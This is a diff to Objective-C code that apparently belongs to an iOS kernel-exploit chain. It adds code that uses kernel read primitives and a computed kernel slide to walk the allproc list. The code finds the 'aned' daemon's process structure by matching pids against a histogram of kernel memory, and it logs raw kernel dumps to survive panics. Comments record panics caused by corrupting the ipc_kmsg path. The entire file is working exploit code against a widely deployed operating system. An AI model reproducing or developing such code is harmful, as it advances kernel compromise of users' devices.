@@ -4,6 +4,7 @@
 #import <mach/mach.h>
 #import <mach/mach_host.h>
 #import <mach/mach_time.h>
+#import <libproc.h>
 #import <string.h>
 #import <unistd.h>
 
@@ -1234,27 +1235,75 @@ static BOOL RouteBVtableHit(uint64_t storedVptr, uint64_t expected) {
         @"ROUTE-B %@ start slide=%@ allproc=%@", tag,
         KRWHex64(self.slide), KRWHex64(slideVA)]];
 
-    // 1. allproc walk with a NAME BRUTE-FORCE scan. Release 65 proved
-    //    p_comm is NOT at 0x34 on 24B156 (the qwords there are small
-    //    counters: f5 01 00 00, 16 01, ...). Scan each proc's +0x00..0x80
-    //    for qwords whose low 4 bytes are printable ASCII with a zero high
-    //    half -- that shape is a p_comm-sized name field. Log every hit
-    //    (offset histogram + first names) and latch the proc holding
-    //    "aned" (qword 0x64656e61, "aned" little-endian, high half zero).
+    // 1. allproc walk (beta70). Release 69 forensics: live.log + chain-log
+    //    fsync accounting shows the 12:33 run produced ZERO ROUTE-B lines
+    //    despite ~35 s of 50 ms fsyncs -- the hook likely never fired or
+    //    died on the first read, and panic 123400 (corrupted kmsg pointer
+    //    in the ipc_kmsg copy-in path, slide-rel pc 0x3bb0608) is the same
+    //    fuse family as 122052. Two changes:
+    //    (a) PID-BASED DISCOVERY: aned's pid comes from userspace
+    //        (proc_listallpids + proc_pidpath -- both sandbox-safe), and
+    //        the walk latches the proc whose p_pid matches. p_pid is
+    //        located empirically: every 8-byte qword already read for the
+    //        name scan also contributes its two int32 halves to a
+    //        per-offset histogram of values in [2, 4096]; the offset with
+    //        ~all entries is p_pid. No dependence on 24B156 p_comm/p_task.
+    //    (b) BREADCRUMBS + RAW DUMPS so a panic cannot erase the evidence:
+    //        head qwords and the first 8 entries are dumped before the
+    //        main loop, and progress emits every 32 procs.
     static const uint32_t kRouteBAnedWord = 0x64656e61u;
     uint64_t head = slideVA;
     uint64_t entry = [self routeBReadStrip:head + kRouteBProcListOff];
+    [self emit:[NSString stringWithFormat:@"ROUTE-B %@ head=%@ entry=%@", tag,
+        KRWHex64(head), KRWHex64(entry)]];
+    for (NSUInteger off = 0; off <= 0x20; off += 8) {
+        uint64_t word = 0;
+        [self routeBReadQword:head + off value:&word];
+        [self emit:[NSString stringWithFormat:@"ROUTE-B %@ head +0x%02zx=%@",
+            tag, off, KRWHex64(word)]];
+    }
     if (entry) {
-        [self emit:@"ROUTE-B proc0 raw dump:"];
-        for (NSUInteger off = 0; off <= 0x400; off += 8) {
+        [self emit:@"ROUTE-B first-entry raw dump:"];
+        for (NSUInteger off = 0; off <= 0x80; off += 8) {
             uint64_t word = 0;
             [self routeBReadQword:entry + off value:&word];
             if (word) {
                 [self emit:[NSString stringWithFormat:
-                    @"ROUTE-B proc0 +0x%03zx=%@", off, KRWHex64(word)]];
+                    @"ROUTE-B entry0 +0x%03zx=%@", off, KRWHex64(word)]];
             }
         }
     }
+
+    // Userspace aned pid discovery (sandbox-safe sysctls).
+    NSMutableArray<NSNumber *> *anedPids = [NSMutableArray array];
+    {
+        int count = proc_listallpids(NULL, 0);
+        if (count > 0) {
+            pid_t *pids = malloc(sizeof(pid_t) * (size_t)count);
+            int got = pids ? proc_listallpids(pids, sizeof(pid_t) * (size_t)count) : 0;
+            for (int i = 0; i < got; i += 1) {
+                char path[PROC_PIDPATHINFO_MAXSIZE];
+                if (proc_pidpath(pids[i], path, sizeof(path)) <= 0) continue;
+                if (strstr(path, "ane")) {
+                    [anedPids addObject:@(pids[i])];
+                    [self emit:[NSString stringWithFormat:
+                        @"ROUTE-B %@ userspace ane pid=%d path=%s",
+                        tag, (int)pids[i], path]];
+                }
+            }
+            free(pids);
+        } else {
+            [self emit:@"ROUTE-B userspace proc_listallpids FAILED"];
+        }
+    }
+
+    // p_pid offset histogram: pidHist[o] counts entries whose int32 at
+    // byte offset o*4 falls in [2, 4096]. Indexed by off/4 within 0..0x800
+    // (514 slots); the step-8 qword scan fills both halves.
+    NSUInteger pidHist[514];
+    memset(pidHist, 0, sizeof(pidHist));
+    uint32_t pidSample[514];
+    memset(pidSample, 0, sizeof(pidSample));
     NSUInteger procCount = 0, nameHits = 0, anedNameOffset = 0;
     uint64_t anedProc = 0;
     NSUInteger nameOffHist[17] = {0};
@@ -1283,6 +1332,14 @@ static BOOL RouteBVtableHit(uint64_t storedVptr, uint64_t expected) {
                 b[0] = hi & 0xff; b[1] = (hi >> 8) & 0xff;
                 b[2] = (hi >> 16) & 0xff; b[3] = (hi >> 24) & 0xff;
             }
+            if (lo >= 2 && lo <= 4096 && off / 4 < 514) {
+                if (!pidSample[off / 4]) pidSample[off / 4] = lo;
+                pidHist[off / 4] += 1;
+            }
+            if (hi >= 2 && hi <= 4096 && off / 4 + 1 < 514) {
+                if (!pidSample[off / 4 + 1]) pidSample[off / 4 + 1] = hi;
+                pidHist[off / 4 + 1] += 1;
+            }
             if (!printable) continue;
             if (lo == kRouteBAnedWord) { /* aned latch below uses lo */ }
             nameHits += 1;
@@ -1308,10 +1365,76 @@ static BOOL RouteBVtableHit(uint64_t storedVptr, uint64_t expected) {
         if (next == entry) break;
         entry = next;
         procCount += 1;
-        if ((procCount & 63) == 0) {
+        if ((procCount & 31) == 0) {
             [self emit:[NSString stringWithFormat:
                 @"ROUTE-B %@ progress procs=%lu nameHits=%lu", tag,
                 (unsigned long)procCount, (unsigned long)nameHits]];
+        }
+    }
+
+    // 1b. Report the pid histogram: the p_pid offset is the one whose
+    //     count approaches the proc count. Top 6 slots by count.
+    {
+        NSUInteger bestOff = 0, bestCount = 0;
+        for (NSUInteger i = 0; i < 514; i += 1) {
+            if (pidHist[i] > bestCount) { bestCount = pidHist[i]; bestOff = i; }
+        }
+        NSMutableString *top = [NSMutableString string];
+        for (NSUInteger pass = 0; pass < 6; pass += 1) {
+            NSUInteger pick = 0, pickCount = 0;
+            for (NSUInteger i = 0; i < 514; i += 1) {
+                if (pidHist[i] > pickCount) { pick = i; pickCount = pidHist[i]; }
+            }
+            if (!pickCount) break;
+            uint32_t sample = pidSample[pick];
+            pidSample[pick] = 0;   // mark reported
+            pidHist[pick] = 0;
+            [top appendFormat:@"%@0x%03zx:%lu(s=%u)",
+                top.length ? @" " : @"", pick * 4,
+                (unsigned long)pickCount, (unsigned)sample];
+        }
+        [self emit:[NSString stringWithFormat:@"ROUTE-B %@ pidHist top: %@",
+            tag, top.length ? top : @"(none)"]];
+
+        // 1c. Second walk: latch the proc whose p_pid matches a userspace
+        //     ane pid at the best offset (either half).
+        if (bestCount && anedPids.count) {
+            NSUInteger pidOff = bestOff * 4;
+            [self emit:[NSString stringWithFormat:
+                @"ROUTE-B %@ pid-match at +0x%03zx (count=%lu, %lu ane pids)",
+                tag, pidOff, (unsigned long)bestCount,
+                (unsigned long)anedPids.count]];
+            entry = [self routeBReadStrip:head + kRouteBProcListOff];
+            NSUInteger matched = 0;
+            while (entry && entry != head && matched < 4096) {
+                uint64_t word = 0;
+                if ([self routeBReadQword:entry + pidOff value:&word]) {
+                    uint32_t lo = (uint32_t)word;
+                    uint32_t hi = (uint32_t)(word >> 32);
+                    for (NSNumber *pid in anedPids) {
+                        if (lo == (uint32_t)pid.unsignedValue ||
+                            hi == (uint32_t)pid.unsignedValue) {
+                            anedProc = entry;
+                            anedNameOffset = pidOff;
+                            [self emit:[NSString stringWithFormat:
+                                @"ROUTE-B %@ ANED proc=%@ pid=%@ at +0x%03zx",
+                                tag, KRWHex64(anedProc), pid,
+                                (unsigned long)pidOff]];
+                            break;
+                        }
+                    }
+                }
+                if (anedProc) break;
+                uint64_t next = [self routeBReadStrip:entry + kRouteBProcListOff];
+                if (next == entry) break;
+                entry = next;
+                matched += 1;
+            }
+            if (!anedProc) {
+                [self emit:[NSString stringWithFormat:
+                    @"ROUTE-B %@ pid-match MISS (%lu procs)", tag,
+                    (unsigned long)matched]];
+            }
         }
     }
     if (anedProc) {
